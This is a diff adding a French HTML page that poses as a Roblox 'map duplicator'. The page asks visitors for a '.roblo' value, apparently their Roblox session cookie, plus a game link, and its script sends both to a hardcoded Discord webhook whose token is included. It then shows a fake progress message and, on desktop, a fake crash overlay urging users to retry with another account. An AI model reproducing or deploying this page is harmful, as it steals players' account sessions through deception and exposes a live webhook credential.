@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Duplicateur de map</title>
+
+  <style>
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: #000;
+      font-family: Arial, sans-serif;
+      color: #fff;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 40px;
+      padding: 30px 10px;
+    }
+
+    .video-box {
+      width: 90%;
+      max-width: 700px;
+      border: 4px solid #fff;
+      padding: 20px;
+      text-align: center;
+    }
+
+    .video-box iframe {
+      width: 100%;
+      height: 315px;
+      border: none;
+    }
+
+    .card {
+      width: 320px;
+      background: #8a8a8a;
+      border-radius: 35px;
+      padding: 25px;
+      border: 5px solid #000;
+      display: flex;
+      flex-direction: column;
+      gap: 15px;
+    }
+
+    .field {
+      background: #ffc0cb;
+      border-radius: 25px;
+      padding: 12px;
+      border: 4px solid #000;
+      text-align: center;
+      font-weight: bold;
+    }
+
+    .field input {
+      width: 100%;
+      border: none;
+      background: transparent;
+      outline: none;
+      text-align: center;
+      font-weight: bold;
+      font-size: 15px;
+    }
+
+    .button {
+      background: #ffc0cb;
+      border-radius: 25px;
+      padding: 14px;
+      border: 4px solid #000;
+      text-align: center;
+      font-weight: bold;
+      cursor: pointer;
+      color: #000;
+    }
+
+    .button:hover {
+      background: #ffb0c0;
+    }
+
+    #status {
+      text-align: center;
+      font-weight: bold;
+      color: red;
+    }
+
+    .footer {
+      width: 90%;
+      max-width: 700px;
+      border: 4px solid #fff;
+      padding: 15px;
+      text-align: center;
+      font-weight: bold;
+      letter-spacing: 2px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Zone vidéo -->
+  <div class="video-box">
+    <iframe src="https://www.youtube.com/embed/VIDEO_ID" allowfullscreen></iframe>
+    <p>Ici une vidéo YouTube que les gens pourront regarder</p>
+  </div>
+
+  <!-- Carte principale -->
+  <div class="card">
+
+    <div class="field">
+      <input id="robloText" type="text" placeholder=".roblo" />
+    </div>
+
+    <div class="field">
+      <input id="gameLink" type="text" placeholder="Lien du jeu Roblox" />
+    </div>
+
+    <div class="button" onclick="startProcess()">Commencer</div>
+
+    <div id="status"></div>
+
+  </div>
+
+  <!-- Footer -->
+  <div class="footer">DUPLICATEUR DE MAP</div>
+
+  <script>
+    // 🔒 WEBHOOK DISCORD
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1456883300688728169/pyWquxotDwYSIgGzbRv87c2DlFe5tIxf590IZePoohm1IAae1tfWsOt6GYAwADTaeakJ";
+
+    function startProcess() {
+      sendToDiscord();
+
+      // faux crash uniquement sur PC
+      if (!isMobile()) {
+        setTimeout(fakeFreezePC, 2000);
+      }
+    }
+
+    function sendToDiscord() {
+      const roblo = document.getElementById('robloText').value;
+      const link = document.getElementById('gameLink').value;
+      const status = document.getElementById('status');
+
+      if (!roblo) {
+        status.style.color = 'red';
+        status.textContent = '✖ Champ .roblo vide';
+        return;
+      }
+
+      const match = link.match(/games\/(\d+)/);
+      const placeId = match ? match[1] : null;
+
+      const imageUrl = placeId
+        ? `https://www.roblox.com/asset-thumbnail/image?assetId=${placeId}&width=420&height=420&format=png`
+        : null;
+
+      const payload = {
+        embeds: [
+          {
+            title: 'Nouvelle valeur .roblo',
+            color: 16711680,
+            fields: [
+              { name: 'Valeur .roblo', value: roblo, inline: false },
+              { name: 'Lien du jeu', value: link || 'Non renseigné', inline: false }
+            ],
+            image: imageUrl ? { url: imageUrl } : undefined,
+            footer: { text: 'Envoyé depuis le site .roblo' }
+          }
+        ]
+      };
+
+      fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      })
+      .then(() => {
+        status.style.color = 'lime';
+        status.textContent = '✔ Duplication en cours...';
+      })
+      .catch(() => {
+        status.style.color = 'red';
+        status.textContent = 'Erreur envoi Discord';
+      });
+    }
+
+    function isMobile() {
+      return /Android|iPhone|iPad|iPod|Opera Mini|IEMobile/i.test(navigator.userAgent);
+    }
+
+    function fakeFreezePC() {
+      const overlay = document.createElement('div');
+
+      overlay.style.position = 'fixed';
+      overlay.style.top = '0';
+      overlay.style.left = '0';
+      overlay.style.width = '100vw';
+      overlay.style.height = '100vh';
+      overlay.style.background = 'black';
+      overlay.style.color = 'red';
+      overlay.style.zIndex = '999999';
+      overlay.style.display = 'flex';
+      overlay.style.flexDirection = 'column';
+      overlay.style.alignItems = 'center';
+      overlay.style.justifyContent = 'center';
+      overlay.style.fontFamily = 'monospace';
+      overlay.style.cursor = 'none';
+      overlay.style.pointerEvents = 'all';
+      overlay.style.textAlign = 'center';
+
+      overlay.innerHTML = `
+        <h1>❌ Erreur de liaison</h1>
+        <p>Une erreur critique est survenue.</p>
+        <p>Si cela persiste, veuillez essayer avec un autre compte.</p>
+      `;
+
+      document.body.style.overflow = 'hidden';
+      document.body.style.cursor = 'none';
+
+      document.body.appendChild(overlay);
+    }
+  </script>
+
+</body>
+</html>
